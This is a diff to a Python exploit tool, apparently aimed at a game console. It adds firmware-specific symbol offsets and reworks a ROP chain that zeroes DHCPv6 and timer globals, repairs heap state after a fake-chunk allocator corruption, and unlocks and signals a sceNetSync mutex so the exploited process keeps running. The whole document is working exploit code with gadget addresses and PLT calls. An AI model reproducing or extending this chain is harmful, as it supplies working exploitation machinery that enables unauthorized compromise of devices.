@@ -16,9 +16,11 @@ def set_firmware(fw):
     global LK, LK_SYSCTLBYNAME, LK_POP_RBX_R14, LK_KERNEL_DLSYM
     global N_SENDNOTIF, N_PLT_USLEEP, N_PLT_IOCTL, N_PLT_SOCKETEX
     global N_PLT_BIND, N_PLT_LISTEN, N_PLT_ACCEPT, N_PLT_READ, N_PLT_MEMCPY
-    global N_PLT_PTHREAD_CREATE, N_PLT_PTHREAD_JOIN
+    global N_PLT_PTHREAD_CREATE, N_PLT_PTHREAD_JOIN, N_PLT_MUTEX_UNLOCK
     global N_SET_SYSCTL, N_GET_SYSCTL
     global N_OFF_CONN_FD, N_OFF_TMR6, N_OFF_TMR6_HEAD
+    global N_BUF_RECV, N_DATA_START, N_SESSION_HEAD
+    global N_SYNC_OBJ_PTR, N_SYNC_SIGNAL, N_THREAD_EXIT
 
     _active_fw = fw
     _lc = get_fw(LC_GADGETS, fw)
@@ -55,12 +57,19 @@ def set_firmware(fw):
     N_PLT_MEMCPY = _sn['plt_memcpy']
     N_PLT_PTHREAD_CREATE = _sn['plt_pthread_create']
     N_PLT_PTHREAD_JOIN   = _sn['plt_pthread_join']
+    N_PLT_MUTEX_UNLOCK   = _sn['plt_pthread_mutex_unlock']
     N_SET_SYSCTL = _sn['set_sysctl']
     N_GET_SYSCTL = _sn['get_sysctl']
 
-    N_OFF_CONN_FD   = _sn['buf_recv'] + 0x1000
-    N_OFF_TMR6      = _sn['timer_mgr']
-    N_OFF_TMR6_HEAD = _sn['timer_mgr'] + 8
+    N_OFF_CONN_FD    = _sn['buf_recv'] + 0x1000
+    N_OFF_TMR6       = _sn['timer_mgr']
+    N_OFF_TMR6_HEAD  = _sn['timer_mgr'] + 8
+    N_BUF_RECV       = _sn['buf_recv']
+    N_DATA_START     = _sn['data_start']
+    N_SESSION_HEAD   = _sn['session_head']
+    N_SYNC_OBJ_PTR   = _sn['sync_obj_ptr']
+    N_SYNC_SIGNAL    = _sn.get('sync_signal')
+    N_THREAD_EXIT    = _sn.get('thread_exit')
 
 set_firmware('13.20')
 
@@ -227,27 +236,28 @@ class Rop:
             fake chunk into free list → corrupts allocator → libssl2 OOM)"""
         N = self.N
         LOAD = self.LC + LC_LOAD_RDI
+        tmr = N_OFF_TMR6
+        sh = N_SESSION_HEAD
 
         # Zero: timer_mgr, session_list, BSS artifacts, ALL DHCPv6 globals
         self.pop_rax(0)
         self.pop_rdi(N + N_OFF_TMR6_HEAD);  self.store()
-        self.pop_rdi(N + 0x65238);          self.store()  # timer free_head
-        self.pop_rdi(N + 0x65240);          self.store()  # timer free_tail
-        self.pop_rdi(N + 0x65218);          self.store()  # session_list.next
-        self.pop_rdi(N + 0x65220);          self.store()  # session_list.prev
+        self.pop_rdi(N + tmr + 0x10);       self.store()  # timer free_head
+        self.pop_rdi(N + tmr + 0x18);       self.store()  # timer free_tail
+        self.pop_rdi(N + sh);               self.store()  # session_list.next
+        self.pop_rdi(N + sh + 8);           self.store()  # session_list.prev
         self.pop_rdi(N + 0x50008);          self.store()  # BSS unlink artifact
         self.pop_rdi(N + 0x50010);          self.store()  # BSS unlink artifact
         # Zero DHCPv6 globals: fds, thread, memory, state flags
-        for off in range(0x65218, 0x65270, 8):
+        for off in range(sh, sh + 0x58, 8):
             self.pop_rdi(N + off);          self.store()
         # Restore data_start to correct buffer base
-        self.pop_rax(N + 0x49170)
-        self.pop_rdi(N + 0x49160)
+        self.pop_rax(N + N_BUF_RECV)
+        self.pop_rdi(N + N_DATA_START)
         self.store()
         # Release sceNetSync(3) — the DHCPv6 thread holds this lock.
         # Unlock mutex, then signal so the next waiter can proceed.
-        # sync_obj = *(N+0x40018)
-        self.pop_rdi(N + 0x40018)
+        self.pop_rdi(N + N_SYNC_OBJ_PTR)
         self.qw(LOAD)                       # RAX = sync_obj ptr
         unlock_slot = self.pos() + 8
         self.pop_rdi(0)
@@ -256,11 +266,11 @@ class Rop:
         self.align()
         self.set(unlock_slot, self.addr(self.pos() + 8))
         self.pop_rdi(0)                      # patched to sync_obj
-        self.qw(N + 0x31990)                 # PLT_scePthreadMutexUnlock
+        self.qw(N + N_PLT_MUTEX_UNLOCK)
         # Signal: sceNetSyncSignal(sync_id=3, value=1)
         # This sets signal value and broadcasts condvar.
         self.align()
-        self.pop_rdi(N + 0x40018)
+        self.pop_rdi(N + N_SYNC_OBJ_PTR)
         self.qw(LOAD)                       # RAX = sync_obj
         sig_slot = self.pos() + 8
         self.pop_rdi(0)
@@ -269,7 +279,7 @@ class Rop:
         self.set(sig_slot, self.addr(self.pos() + 8))
         self.pop_rdi(0)                      # patched to sync_obj
         self.pop_rsi(1)                      # signal value = 1
-        self.qw(N + 0x1DD0)                  # sceNetSyncSignal(sync_obj, 1)
+        self.qw(N + N_SYNC_SIGNAL)
 
     def call5_lk(self, name, a1, a2, a3, a4):
         """Call a 5-arg LK function.  5th arg (R8) is stale — OK for
